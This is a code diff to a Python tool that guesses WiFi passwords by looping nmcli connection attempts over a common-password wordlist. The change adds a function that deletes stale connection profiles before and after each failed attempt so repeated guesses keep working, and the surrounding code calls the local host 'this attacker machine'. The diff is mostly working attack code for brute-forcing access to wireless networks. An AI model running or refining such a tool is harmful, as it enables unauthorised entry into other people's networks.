@@ -82,20 +82,40 @@ def load_wordlist() -> list[str]:
         return ["123456", "password", "12345678", "qwerty"]
 
 
+def _delete_profiles(ssid):
+    """Remove saved connection profile(s) for this SSID so a wrong try can't block
+    the next attempt (the usual reason a naive nmcli loop appears to do nothing)."""
+    try:
+        out = subprocess.run(["nmcli", "-t", "-f", "NAME", "connection", "show"],
+                             capture_output=True, text=True, timeout=10).stdout
+        for name in out.splitlines():
+            name = name.strip()
+            if name == ssid or name.startswith(ssid + " "):
+                subprocess.run(["nmcli", "connection", "delete", name],
+                               capture_output=True, text=True, timeout=10)
+    except Exception:
+        pass
+
+
 def try_connect(ssid, pw, wait=8):
-    """One real nmcli connection attempt. Returns (connected, short_message)."""
+    """One real nmcli connection attempt, cleaning the stale profile before AND
+    after a failure. Returns (connected, short_message)."""
+    _delete_profiles(ssid)
     try:
         p = subprocess.run(["nmcli", "-w", str(wait), "dev", "wifi", "connect", ssid,
                             "password", pw], capture_output=True, text=True, timeout=wait + 5)
         out = ((p.stdout or "") + (p.stderr or "")).strip().lower()
         ok = p.returncode == 0 and ("successfully" in out or "activated" in out)
-        return ok, (out.splitlines()[-1] if out else f"(nmcli exited {p.returncode})")
+        msg = (out.splitlines()[-1] if out else f"(nmcli exited {p.returncode})")
     except FileNotFoundError:
         return False, "nmcli not found"
     except subprocess.TimeoutExpired:
-        return False, "timed out"
+        ok, msg = False, "timed out"
     except Exception as exc:  # noqa: BLE001
-        return False, str(exc)
+        ok, msg = False, str(exc)
+    if not ok:
+        _delete_profiles(ssid)
+    return ok, msg
 
 
 def inject_css():
@@ -217,22 +237,6 @@ def scan_lan(timeout=3):
     entries.append({"ip": my, "mac": "(this attacker machine)"})
     return sorted({e["ip"]: e for e in entries}.values(),
                   key=lambda e: tuple(int(x) for x in e["ip"].split(".")))
-
-
-def connect_wifi(ssid: str, pw: str):
-    """Actually try to join the WiFi with the recovered password. (ok, output)."""
-    try:
-        p = subprocess.run(["nmcli", "-w", "15", "dev", "wifi", "connect", ssid, "password", pw],
-                           capture_output=True, text=True, timeout=25)
-        out = (p.stdout or "") + (p.stderr or "")
-        ok = p.returncode == 0 and ("successfully" in out.lower() or "activated" in out.lower())
-        return ok, out.strip() or f"(nmcli exited {p.returncode})"
-    except FileNotFoundError:
-        return False, "nmcli not found"
-    except subprocess.TimeoutExpired:
-        return False, "connection attempt timed out"
-    except Exception as exc:  # noqa: BLE001
-        return False, str(exc)
 
 
 def make_stub_tone(seconds=2.0, freq=440) -> bytes:
